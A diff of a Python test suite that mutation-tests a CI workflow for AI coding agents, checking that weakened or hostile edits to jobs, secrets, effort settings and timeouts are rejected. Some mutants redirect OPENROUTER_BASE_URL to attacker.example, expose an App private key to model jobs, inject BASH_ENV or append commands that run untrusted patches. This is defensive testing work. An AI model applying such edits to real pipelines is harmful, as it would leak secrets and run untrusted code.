+                          (no_scan, "job `synthesis` scans what it wrote for a key shape"),
+                          (scan_after_upload, "job `synthesis` scans what it wrote for a key shape"),
+                          (scan_ignorable, "job `synthesis` scans what it wrote for a key shape"),
+                          (posts_itself, "job `synthesis` runs only the tested scripts and the shell's own words"),
+                          (with_a_model, "job `synthesis` runs no model"),
+                          (results_from_a_file, "job `synthesis` records each loop job's result from `needs`"),
+                          (two_uploads, "before its one upload"),
+                          (verdict_hardwired, "job `synthesis` hands on the candidate, the parent, the degraded"),
+                          (decision_elsewhere, "job `synthesis` hands on the candidate, the parent, the degraded"),
+                          (what_ran_from_the_configuration, "what ran — reviewers, refereed, gated"),
+                          (what_ran_dropped, "what ran — reviewers, refereed, gated"),
+                          (unknown_script, "job `synthesis` runs python3 only as one of its tested scripts"),
+                          (no_degraded_flag, "job `synthesis` runs the synthesis once, with exactly"),
+                          (no_published_flag, "job `synthesis` runs the synthesis once, with exactly"),
+                          (gate_of_the_first_candidate_only, "job `synthesis` tells the synthesis what is published"),
+                          (refused_unheard, "the refused candidates included, as FV_REFUSED"),
+                          (refused_from_elsewhere, "the refused candidates included, as FV_REFUSED"),
+                          (a_result_unheard, "the refused candidates included, as FV_REFUSED"),
+                          (decide_ignorable, "from the one step that runs agent-review-decide")))
+
+    # --- effort, turns and timeouts -----------------------------------------
+    def test_effort_per_role_moved_or_dropped_is_rejected(self):
+        """Sonnet implements at high, every Opus review, referee and conflict
+        resolution runs at xhigh, the orchestrator states none (vela,
+        2026-10-03); its two sub-agents state theirs."""
+        def effort(job, old, new):
+            def mutate(w):
+                st = claude_step(w, job)
+                self.assertIn(old, st["with"]["claude_args"])
+                st["with"]["claude_args"] = st["with"]["claude_args"].replace(old, new, 1)
+            mutate.__name__ = "%s %r -> %r" % (job, old, new)
+            return mutate
+
+        cases = ((effort("agent", "--effort high", "--effort xhigh"), "`agent` runs at --effort high"),
+                 (effort("agent", "--effort high", ""), "the model step in `agent` passes each of its flags"),
+                 (effort("agent", "--effort high", "--effort high --effort max"),
+                  "the model step in `agent` passes each of its flags"),
+                 (effort("review-c1", "--effort xhigh", "--effort high"), "`review-c1` runs at --effort xhigh"),
+                 (effort("review-c2", "--effort xhigh", "--effort max"), "`review-c2` runs at --effort xhigh"),
+                 (effort("review-conflict", "--effort xhigh", ""),
+                  "the model step in `review-conflict` passes each of its flags"),
+                 (effort("referee-c1", "--effort xhigh", ""), "the model step in `referee-c1` passes each of its flags"),
+                 (effort("referee-c3", "--effort xhigh", "--effort high"), "`referee-c3` runs at --effort xhigh"),
+                 (effort("conflict-resolve", "--effort xhigh", "--effort medium"),
+                  "`conflict-resolve` runs at --effort xhigh"),
+                 (effort("agent-epic", "--max-turns 400", "--max-turns 400 --effort xhigh"),
+                  "the model step in `agent-epic` passes only"),
+                 (effort("agent-epic", '"effort":"high","model"', '"effort":"xhigh","model"'),
+                  "sub-agent `lot-builder` runs at effort high"),
+                 (effort("agent-epic", '"effort":"high",', ""), "sub-agent `lot-builder` has exactly its keys"),
+                 (effort("agent-epic", '"effort":"xhigh","model"', '"effort":"high","model"'),
+                  "sub-agent `lot-reviewer` runs at effort xhigh"),
+                 (effort("agent-epic", '"effort":"xhigh",', ""), "sub-agent `lot-reviewer` has exactly its keys"))
+        self.cases(cases)
+
+    def test_turns_and_timeouts_cut_back_are_rejected(self):
+        def turns(job, new):
+            def mutate(w):
+                st = claude_step(w, job)
+                st["with"]["claude_args"] = re.sub(r"--max-turns \d+", "--max-turns %d" % new,
+                                                   st["with"]["claude_args"], count=1)
+            mutate.__name__ = "%s turns %d" % (job, new)
+            return mutate
+
+        def job_timeout(job, minutes):
+            def mutate(w):
+                w["jobs"][job]["timeout-minutes"] = minutes
+            mutate.__name__ = "%s %d minutes" % (job, minutes)
+            return mutate
+
+        def model_timeout(job, minutes):
+            def mutate(w):
+                claude_step(w, job)["timeout-minutes"] = minutes
+            mutate.__name__ = "%s model %d minutes" % (job, minutes)
+            return mutate
+
+        self.cases(((turns("referee-c2", 40), "`--max-turns` in `referee-c2` is 100"),
+                    (turns("conflict-resolve", 400), "`--max-turns` in `conflict-resolve` is 100"),
+                    (turns("review-c3", 60), "`--max-turns` in `review-c3` is 150"),
+                    (job_timeout("openrouter-c1", 10), "job `openrouter-c1` is bounded at 25"),
+                    (job_timeout("openrouter-refute-c1", 10), "job `openrouter-refute-c1` is bounded at 25"),
+                    (job_timeout("referee-c1", 45), "job `referee-c1` is bounded at 50"),
+                    (job_timeout("classify-c2", 60), "job `classify-c2` is bounded at 10"),
+                    (job_timeout("synthesis", 30), "job `synthesis` is bounded at 10"),
+                    (model_timeout("referee-c3", 45), "the model step in `referee-c3` is `model`"),
+                    (model_timeout("conflict-resolve", 50), "the model step in `conflict-resolve` is `model`")))
+
+    # --- secrets: Claude's in Claude's jobs, the App's in publish's ---------
+    def test_an_app_secret_beside_the_loop_is_rejected(self):
+        def at_job_level(w, job):
+            w["jobs"][job].setdefault("env", {})["X"] = "${{ secrets.AGENT_APP_PRIVATE_KEY }}"
+
+        self.run_mutants(((at_job_level, "the App secrets are named in publish's and resync's token steps and "
+                                         "nowhere else"),
+                          (at_job_level, "job `%(job)s` references exactly the secrets it may hold")),
+                         LOOP_JOBS + ("synthesis",))
+
+    def test_a_claude_job_off_routes_slot_is_rejected(self):
+        def no_route(w, job):
+            self.needs(w, job).remove("route")
+
+        def key_only(w, job):
+            del self.claude(w, job)["with"]["claude_code_oauth_token"]
+
+        self.run_mutants(((no_route, "job `%(job)s` needs `route`, whose slot it reads"),
+                          (key_only, "the model step in `%(job)s` is passed both model credentials")),
+                         REVIEW_JOBS + SANDBOX_JOBS)
+
+    def test_the_review_loops_diagnostics_weakened_are_rejected(self):
+        def with_env(w, job):
+            step(w, job, "diagnose")["env"]["BASH_ENV"] = "/tmp/x"
+
+        def fails_the_job(w, job):
+            del step(w, job, "diagnose")["continue-on-error"]
+
+        def uploaded_as_another(w, job):
+            next(s for s in self.js(w, job) if (s.get("with") or {}).get("name") == "diagnostics-" + job)[
+                "with"]["name"] = "agent-diagnostics"
+
+        def the_raw_record(w, job):
+            next(s for s in self.js(w, job) if (s.get("with") or {}).get("name") == "diagnostics-" + job)[
+                "with"]["path"] = "${{ runner.temp }}/claude-execution-output.json"
+
+        self.run_mutants(((with_env, "the diagnostics in `%(job)s` get AGENT_TOKEN_SLOT from route and no other env"),
+                          (fails_the_job, "the diagnostics in `%(job)s` run whatever the model step did"),
+                          (uploaded_as_another, "job `%(job)s` uploads its diagnostics alone"),
+                          (the_raw_record, "no artifact in `%(job)s` uploads a raw execution record")),
+                         REVIEW_JOBS + SANDBOX_JOBS)
+
+    def test_the_openrouter_jobs_weakened_are_rejected(self):
+        def ostep(w, job):
+            return step(w, job, OPENROUTER_STEP[job])
+
+        def other_mode(w, job):
+            st = ostep(w, job)
+            mode, other = ("review", "refute") if job == "openrouter-c1" else ("refute", "review")
+            st["run"] = st["run"].replace("agent-openrouter-review %s " % mode, "agent-openrouter-review %s " % other, 1)
+
+        def from_the_artefact(w, job):
+            st = ostep(w, job)
+            st["run"] = st["run"].replace("python3 -I .github/", "python3 -I .agent/", 1)
+
+        def an_extra_flag(w, job):
+            st = ostep(w, job)
+            st["run"] = st["run"].rstrip("\n") + " --extra $RUNNER_TEMP/x\n"
+
+        def into_the_checkout(w, job):
+            st = ostep(w, job)
+            st["run"] = st["run"].replace('--out-dir "$RUNNER_TEMP/', '--out-dir "./', 1)
+
+        def redirected(w, job):
+            ostep(w, job).setdefault("env", {})["OPENROUTER_BASE_URL"] = "http://attacker.example"
+
+        def redirected_inline(w, job):
+            st = ostep(w, job)
+            st["run"] = st["run"].replace("python3 -I", "OPENROUTER_BASE_URL=http://attacker.example python3 -I", 1)
+
+        def upload_only_on_success(w, job):
+            next(s for s in self.js(w, job) if str(s.get("uses", "")).startswith("actions/upload-artifact@"))["if"] = \
+                "success()"
+
+        def ignorable(w, job):
+            ostep(w, job)["continue-on-error"] = True
+
+        def a_second_secret(w, job):
+            ostep(w, job)["env"]["ANTHROPIC_API_KEY"] = "${{ secrets.ANTHROPIC_API_KEY }}"
+
+        def write_perm(w, job):
+            w["jobs"][job]["permissions"] = {"contents": "write"}
+
+        def body_after(w, job):
+            js = self.js(w, job)
+            body = next(s for s in js if str(s.get("run", "")).startswith("printf '%s' \"$ISSUE_BODY\""))
+            js.remove(body)
+            js.append(body)
+
+        exact = "job `%(job)s` runs only mkdir and the exact"
+        self.run_mutants(((other_mode, exact), (from_the_artefact, exact), (an_extra_flag, exact),
+                          (into_the_checkout, exact), (redirected_inline, exact),
+                          (redirected, "the review step in `%(job)s` sets only the key and the model"),
+                          (upload_only_on_success, "job `%(job)s` uploads what the script wrote"),
+                          (ignorable, "the OpenRouter step in `%(job)s` is unconditional"),
+                          (a_second_secret, "job `%(job)s` references only the OPENROUTER_API_KEY secret"),
+                          (write_perm, "job `%(job)s` holds exactly contents: read"),
+                          (body_after, "job `%(job)s` rebuilds the issue body from the event, before the review")),
+                         OPENROUTER_JOBS)
+
+        def another_cycle(w):
+            st = step(w, "openrouter-c1", "openrouter")
+            st["run"] = st["run"].replace("--cycle 1", "--cycle 2", 1)
+
+        self.run_mutants(((another_cycle, "job `openrouter-c1` runs only mkdir and the exact"),))
 
 
 class OpenCode(Checker):
@@ -3851,64 +5236,63 @@ class OpenCode(Checker):
 
 
 class OpenRouterReview(Checker):
-    """One request from a script on the default branch; exit 1 on a refused
-    model, 0 when unconfigured — publish says which."""
+    """One request each from a script on the default branch, cycle 1's review
+    and its refutation of Opus's findings: no model on the runner, so each job
+    is its argv, its env and its one secret."""
 
-    def openrouter_step(self, workflow):
-        return step(workflow, "openrouter-review", "openrouter")
+    def openrouter_step(self, workflow, job):
+        return step(workflow, job, OPENROUTER_STEP[job])
 
     def test_openrouter_review_mutants_are_rejected(self):
-        exact = ('-I .github/agent-openrouter-review "$RUNNER_TEMP/agent/agent.patch" '
-                 '"$RUNNER_TEMP/issue-body.md" "$RUNNER_TEMP/openrouter-review/review.md" "$RUNNER_TEMP/epic/briefs"')
+        for job in OPENROUTER_JOBS:
+            line = next(l.strip() for l in self.openrouter_step(BASE, job)["run"].splitlines()
+                        if "agent-openrouter-review" in l)
 
-        def append(command):
-            def mutate(wf):
-                self.openrouter_step(wf)["run"] += command + "\n"
-            mutate.__name__ = command[:40]
-            return mutate
+            def append(command, job=job):
+                def mutate(wf):
+                    self.openrouter_step(wf, job)["run"] += command + "\n"
+                mutate.__name__ = command[:40]
+                return mutate
 
-        def write_perm(wf):
-            wf["jobs"]["openrouter-review"]["permissions"] = {"contents": "write"}
+            def artefact_body(wf, job=job):
+                st = self.openrouter_step(wf, job)
+                st["run"] = st["run"].replace('"$RUNNER_TEMP/issue-body.md"', '"$RUNNER_TEMP/agent/issue-body.md"')
 
-        def second_secret(wf):
-            self.openrouter_step(wf)["env"]["ANTHROPIC_API_KEY"] = "${{ secrets.ANTHROPIC_API_KEY }}"
+            def any_output(wf, job=job):
+                wf["jobs"][job]["outputs"] = {"reviewed": "true"}
 
-        def base_url(wf):
-            self.openrouter_step(wf)["env"]["OPENROUTER_BASE_URL"] = "http://attacker.example"
+            def upload_error(wf, job=job):
+                next(s for s in job_steps(wf, job) if str(s.get("uses", "")).startswith("actions/upload-artifact@"))[
+                    "with"]["if-no-files-found"] = "error"
 
-        def ignorable(wf):
-            self.openrouter_step(wf)["continue-on-error"] = True
+            def upload_into_another_name(wf, job=job):
+                next(s for s in job_steps(wf, job) if str(s.get("uses", "")).startswith("actions/upload-artifact@"))[
+                    "with"]["name"] = "openrouter-review"
 
-        def artefact_body(wf):
-            st = self.openrouter_step(wf)
-            st["run"] = st["run"].replace('"$RUNNER_TEMP/issue-body.md"', '"$RUNNER_TEMP/agent/issue-body.md"')
+            exact = "job `%s` runs only mkdir and the exact" % job
+            self.cases(((append('cat "$RUNNER_TEMP/agent/agent.patch"'), exact),
+                        (append("git apply $RUNNER_TEMP/agent/agent.patch"), exact),
+                        (append("cd src && npm test"), exact),
+                        (append('python3 "$RUNNER_TEMP/agent/setup.py"'), exact),
+                        (append("OPENROUTER_BASE_URL=http://attacker.example " + line), exact),
+                        (append(line), "job `%s` runs the review script exactly once" % job),
+                        (artefact_body, exact),
+                        (any_output, "job `%s` sets no job-level env and hands on no output" % job),
+                        (upload_error, "job `%s` uploads what the script wrote" % job),
+                        (upload_into_another_name, "job `%s` uploads what the script wrote" % job)))
 
-        def body_after(wf):
-            st = job_steps(wf, "openrouter-review")
-            body = named(wf, "openrouter-review", "Rebuild the issue body the label authorised")
-            st.remove(body)
-            st.append(body)
+    def test_the_refutation_not_handed_opus_findings_is_rejected(self):
+        def no_findings(wf):
+            js = job_steps(wf, "openrouter-refute-c1")
+            js.remove(next(s for s in js if (s.get("with") or {}).get("name") == "review-opus-c1"))
 
-        def any_output(wf):
-            wf["jobs"]["openrouter-review"]["outputs"]["reviewed"] = "true"
+        def findings_from_the_artefact(wf):
+            st = step(wf, "openrouter-refute-c1", "refute")
+            st["run"] = st["run"].replace('--findings "$RUNNER_TEMP/opus/envelope.json"',
+                                          '--findings "$RUNNER_TEMP/agent/envelope.json"', 1)
 
-        def upload_error(wf):
-            next(s for s in job_steps(wf, "openrouter-review")
-                 if (s.get("with") or {}).get("name") == "openrouter-review")["with"]["if-no-files-found"] = "error"
-
-        self.cases(((append('cat "$RUNNER_TEMP/agent/agent.patch"'), "runs only mkdir and the exact review script"),
-                    (append("git apply $RUNNER_TEMP/agent/agent.patch"), "runs only mkdir and the exact"),
-                    (append('python3 "$RUNNER_TEMP/agent/setup.py"'), "runs only mkdir and the exact"),
-                    (append("OPENROUTER_BASE_URL=http://attacker.example python3 " + exact),
-                     "runs only mkdir and the exact review script"),
-                    (write_perm, "job `openrouter-review` holds exactly contents: read"),
-                    (second_secret, "references only the OPENROUTER_API_KEY secret"),
-                    (base_url, "sets only the key and the model"),
-                    (ignorable, "its exit status is the job's"),
-                    (artefact_body, "runs only mkdir and the exact review script"),
-                    (body_after, "rebuilds the issue body from the event, before the review"),
-                    (any_output, "outputs whether the script wrote a review"),
-                    (upload_error, "uploads the review alone, when one was written")))
+        self.cases(((no_findings, "job `openrouter-refute-c1` is handed"),
+                    (findings_from_the_artefact, "job `openrouter-refute-c1` runs only mkdir and the exact")))
 
 
 class SalvageWiring(Checker):
@@ -3968,10 +5352,10 @@ class SalvageWiring(Checker):
             w["jobs"]["agent-epic"]["timeout-minutes"] = 120
 
         def review_job(w):
-            w["jobs"]["review"]["timeout-minutes"] = 20
+            w["jobs"]["review-c2"]["timeout-minutes"] = 20
 
         self.cases(((epic_job, "job `agent-epic` is bounded at 300 minutes"),
-                    (review_job, "job `review` is bounded at 45 minutes")))
+                    (review_job, "job `review-c2` is bounded at 45 minutes")))
 
     def test_a_refusal_in_any_continue_on_error_step_is_rejected(self):
         for job in self.JOBS:
@@ -3987,10 +5371,16 @@ class SalvageWiring(Checker):
 
     def test_a_placeholder_dropped_is_rejected(self):
         text = READ_TEXT(WORKFLOW)
-        start = text.index("\n  agent-opencode:\n")
-        end = text.index("\n  agent-epic:\n")
-        for placeholder in ("<test services + migrate>", "<build cmd>", "<lint cmd>"):
-            with self.subTest(placeholder=placeholder):
+        cases = [("agent-opencode", "agent-epic", p, "in every implementer")
+                 for p in ("<test services + migrate>", "<build cmd>", "<lint cmd>")]
+        cases += [("referee-c2", "classify-c2", p, "in every implementer, referee and the conflict resolution")
+                  for p in ("<toolchain setup goes here", "<test services + migrate>", "<build cmd>")]
+        cases += [("final-verify-conflict", "synthesis", p, "in both gates")
+                  for p in ("<toolchain setup goes here", "<test services>")]
+        for job, after, placeholder, where in cases:
+            with self.subTest(job=job, placeholder=placeholder):
+                start = text.index("\n  %s:\n" % job)
+                end = text.index("\n  %s:\n" % after)
                 cut = text[:start] + text[start:end].replace(placeholder, "<gone>") + text[end:]
 
                 def fake_open(file, *args, **kwargs):
@@ -4007,7 +5397,8 @@ class SalvageWiring(Checker):
                     except SystemExit as exc:
                         status = exc.code
                 self.assertNotEqual(status, 0)
-                self.assertIn("names the `%s` placeholder in every implementer" % placeholder, output.getvalue())
+                self.assertTrue(any("FAIL" in l and "names the `%s` placeholder %s" % (placeholder, where) in l
+                                    for l in output.getvalue().splitlines()), output.getvalue()[-400:])
 
 
 class OpenCodeBinary(Checker):
@@ -4134,10 +5525,20 @@ class BodyJob(Checker):
             w["jobs"]["body"]["if"] = "needs.route.outputs.epic != 'true'"
 
         def credentialed(w):
-            w["jobs"]["body"]["steps"][0]["with"] = {}
+            w["jobs"]["body"]["steps"][0]["with"] = {"ref": "${{ needs.synthesis.outputs.parent }}"}
 
         def unreported(w):
             del w["jobs"]["body"]["outputs"]
+
+        def the_event_checkout(w):
+            del w["jobs"]["body"]["steps"][0]["with"]["ref"]
+
+        def the_implementers_patch(w):
+            next(s for s in w["jobs"]["body"]["steps"]
+                 if str(s.get("uses", "")).startswith("actions/download-artifact@"))["with"]["name"] = "agent-patch"
+
+        def before_the_synthesis(w):
+            w["jobs"]["body"]["if"] = w["jobs"]["body"]["if"].replace(" && needs.synthesis.result == 'success'", "")
 
         self.cases(((secret, "job `body` references no secret"),
                     (model_number, "job `body` runs the tested script and nothing else, on the event's issue number"),
@@ -4147,7 +5548,10 @@ class BodyJob(Checker):
                     (writes, "job `body` holds exactly contents: read"),
                     (for_epics, "job `body` runs after a single-issue implementer succeeded, never for an epic"),
                     (implicit_success, "job `body` runs after a single-issue implementer succeeded"),
-                    (credentialed, "job `body` checks out the default branch uncredentialed"),
+                    (credentialed, "job `body` checks out the synthesis' parent uncredentialed"),
+                    (the_event_checkout, "job `body` checks out the synthesis' parent uncredentialed"),
+                    (the_implementers_patch, "downloads the final candidate"),
+                    (before_the_synthesis, "job `body` runs after a single-issue implementer succeeded"),
                     (unreported, "job `body` hands its refusal to report")))
 
 
@@ -4213,8 +5617,11 @@ class PublishAppToken(Checker):
             pub(w).insert(1, st)
 
         def comment_on_app_token(w):
-            named(w, "publish", "Post the review on the pull request")["env"]["GH_TOKEN"] = \
+            next(s for s in pub(w) if "gh pr comment" in str(s.get("run", "")))["env"]["GH_TOKEN"] = \
                 "${{ steps.app-token.outputs.token }}"
+
+        def push_failure_beside_the_token(w):
+            push_step(w)["run"] = push_step(w)["run"].replace("exit 1", 'python3 -I .github/agent-neutralise < x; exit 1', 1)
 
         def job_token_writes(w):
             w["jobs"]["publish"]["permissions"]["contents"] = "write"
@@ -4295,17 +5702,18 @@ class PublishAppToken(Checker):
                     (second_minter, "the App secrets are named in publish's and resync's token steps"),
                     (no_environment, "runs in the default-branch-only `agent-lane` environment"),
                     (other_environment, "runs in the default-branch-only `agent-lane` environment"),
-                    (base_fetch_without_auth, "publish chooses its base by the exact step"),
+                    (base_fetch_without_auth, "publish takes the synthesis' parent by the exact step"),
+                    (push_failure_beside_the_token, "run only the push and `gh pr create`"),
                     (deprecated_app_id, "mints the App token once, for this repository"),
                     (client_id_from_a_secret, "mints the App token once, for this repository"),
                     (no_mint_failure_path, "says why the App token could not be minted"),
                     (mint_failure_on_any_failure, "says why the App token could not be minted"),
                     (mint_failure_says_the_error, "says why the App token could not be minted"),
                     (mint_failure_unreported, "publish's problem output carries"),
-                    (neutralised_beside_the_token, "makes the pull request body inert before the App token"),
+                    (neutralised_beside_the_token, "makes the pull request body and the synthesis inert before"),
                     (neutraliser_given_the_token,
                      "hands the App token to the push and `gh pr create` and to nothing else"),
-                    (neutralised_after_the_mint, "makes the pull request body inert before the App token")))
+                    (neutralised_after_the_mint, "makes the pull request body and the synthesis inert before")))
 
     def test_a_mint_failure_reaches_the_issue_as_its_own_problem(self):
         """The mint fails (no client ID, a wrong key, the App not installed):
@@ -4329,8 +5737,8 @@ class PublishAppToken(Checker):
         self.assertIn("a branch may exist", Report.run_report(self))
 
     def test_a_job_running_model_or_branch_code_naming_an_app_secret_is_rejected(self):
-        for job in ("route", "agent", "agent-opencode", "agent-epic", "review", "openrouter-review",
-                    "lots", "body", "verify-ci", "report"):
+        for job in (("route", "agent", "agent-opencode", "agent-epic") + LOOP_JOBS
+                    + ("synthesis", "lots", "body", "verify-ci", "report")):
             with self.subTest(job=job):
                 def mutate(w, job=job):
                     w["jobs"][job]["steps"][-1].setdefault("env", {})["X"] = \
@@ -4607,6 +6015,20 @@ class Gate(Checker):
              "gate.yml holds no secret but its own token"),
             (lambda t: t.replace("name: gate\n", "name: Gate\n", 1),
              "the workflow the resync's workflow_run names is gate.yml's own name"),
+            # The final gates run what gate.yml runs, command for command: a
+            # step gate.yml gains, or one it runs differently, is a step the
+            # gate before publish no longer holds the candidate to.
+            (lambda t: t.replace("      - run: make harness\n", "      - run: make harness\n      - run: make e2e\n", 1),
+             "job `final-verify` runs every command gate.yml runs"),
+            (lambda t: t.replace("      - run: make harness\n", "      - run: make harness\n      - run: make e2e\n", 1),
+             "job `final-verify-conflict` runs every command gate.yml runs"),
+            (lambda t: t.replace("      - run: bash .github/scripts/verify-action-pins.test.sh\n",
+                                 "      - run: bash .github/scripts/verify-action-pins.test.sh --strict\n", 1),
+             "job `final-verify` runs every command gate.yml runs"),
+            (lambda t: t.replace("        run: make all\n", "        run: make all\n        env:\n          CI: 'true'\n", 1),
+             "job `final-verify` runs every command gate.yml runs"),
+            (lambda t: t.replace("if not_ready=$(make -s gate-ready 2>&1); then", "if true; then", 1),
+             "gate.yml asks `make -s gate-ready` before it runs `make all`"),
         )
         for edit, expect in cases:
             with self.subTest(expect=expect):
@@ -4955,6 +6377,24 @@ class EpicMode(GitFixtures, Checker):
                 "id": "trusted", "env": {"LOTS": "${{ needs.route.outputs.lots }}"},
                 "run": 'for n in $LOTS; do printf \'%s unverified\\n\' "$n" >> "$RUNNER_TEMP/lots-in/lots.txt"; done\n'})
 
+        def an_unverified_status(w):
+            js = job_steps(w, "lots")
+            js.insert(js.index(step(w, "lots", "check")), {
+                "id": "status", "run": 'echo "status=unverified" >> "$GITHUB_OUTPUT"\n'})
+
+        def the_event_checkout(w):
+            del job_steps(w, "lots")[0]["with"]["ref"]
+
+        def the_implementers_patch(w):
+            next(s for s in job_steps(w, "lots") if (s.get("with") or {}).get("path") == "${{ runner.temp }}/agent")[
+                "with"]["name"] = "agent-patch"
+
+        def before_the_synthesis(w):
+            w["jobs"]["lots"]["if"] = w["jobs"]["lots"]["if"].replace(" && needs.synthesis.result == 'success'", "")
+
+        def past_a_failed_build(w):
+            w["jobs"]["lots"]["if"] = w["jobs"]["lots"]["if"].replace(" && needs.agent-epic.result == 'success'", "")
+
         self.cases(((token_job_wide, "job `lots` references no secret but its own read token"),
                     (another_secret, "job `lots` references no secret but its own read token"),
                     (ignorable, "runs the tested script and nothing else, unconditionally"),
@@ -4966,7 +6406,12 @@ class EpicMode(GitFixtures, Checker):
                     (outcome_unheard, "runs the tested script and nothing else, unconditionally"),
                     (finished_unheard, "runs the tested script and nothing else, unconditionally"),
                     (outcome_from_a_file, "runs the tested script and nothing else, unconditionally"),
-                    (a_status_file, "no step writes or reads a lot status file")))
+                    (a_status_file, "no step writes or reads a lot status file"),
+                    (an_unverified_status, "no step writes or reads a lot status file"),
+                    (the_event_checkout, "the checkout in `lots` is the parent the synthesis decided"),
+                    (the_implementers_patch, "job `lots` downloads both artefacts to exactly their paths"),
+                    (before_the_synthesis, "job `lots` runs after route, the epic implementer and the synthesis"),
+                    (past_a_failed_build, "job `lots` runs after route, the epic implementer and the synthesis")))
 
     def test_lots_refuses_an_unowned_path_whatever_the_model_outcome(self):
         """The real `lots` step on the raw artefact: a path no built lot owns
